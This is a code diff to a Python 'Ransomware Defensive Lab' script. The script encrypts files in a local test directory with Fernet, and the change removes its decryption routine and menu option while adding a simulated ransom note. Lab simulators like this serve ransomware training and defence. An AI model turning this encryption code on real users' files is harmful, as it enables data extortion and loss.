@@ -1,10 +1,12 @@
 import os
-from cryptography.fernet import Fernet, InvalidToken
+
+from cryptography.fernet import Fernet
 
 
 TARGET_DIRECTORY = "test_files"
 KEY_FILE = "key.key"
 SCRIPT_FILE = "ransomware.py"
+NOTE_FILE = "ransom_note.txt"
 
 
 def generate_key():
@@ -47,16 +49,6 @@ def encrypt_file(file_path, fernet):
         file.write(encrypted_data)
 
 
-def decrypt_file(file_path, fernet):
-    with open(file_path, "rb") as file:
-        encrypted_data = file.read()
-
-    decrypted_data = fernet.decrypt(encrypted_data)
-
-    with open(file_path, "wb") as file:
-        file.write(decrypted_data)
-
-
 def encrypt_test_files():
     if not os.path.isdir(TARGET_DIRECTORY):
         print(f"Test directory not found: {TARGET_DIRECTORY}")
@@ -84,48 +76,20 @@ def encrypt_test_files():
     print(f"\nEncryption complete. Encrypted {encrypted_count} file(s).")
     print(f"The key is stored in: {KEY_FILE}")
 
-
-def decrypt_test_files():
-    if not os.path.isdir(TARGET_DIRECTORY):
-        print(f"Test directory not found: {TARGET_DIRECTORY}")
-        return
-
-    try:
-        key = load_key()
-    except FileNotFoundError as error:
-        print(error)
-        return
-
-    fernet = Fernet(key)
-    files = locate_files(TARGET_DIRECTORY)
-    decrypted_count = 0
-
-    for file_path in files:
-        try:
-            decrypt_file(file_path, fernet)
-            print(f"Decrypted: {file_path}")
-            decrypted_count += 1
-        except InvalidToken:
-            print(f"Skipped: {file_path} is not encrypted with this key")
-        except Exception as error:
-            print(f"Failed to decrypt {file_path}: {error}")
-
-    print(f"\nDecryption complete. Decrypted {decrypted_count} file(s).")
+    if os.path.isfile(NOTE_FILE):
+        print(f"Read the simulated ransom note: {NOTE_FILE}")
 
 
 def main():
     print("Ransomware Defensive Lab")
     print("1. Encrypt test files")
-    print("2. Decrypt test files")
-    print("3. Exit")
+    print("2. Exit")
 
     choice = input("Choose an option: ").strip()
 
     if choice == "1":
         encrypt_test_files()
     elif choice == "2":
-        decrypt_test_files()
-    elif choice == "3":
         print("Exiting.")
     else:
         print("Invalid option.")
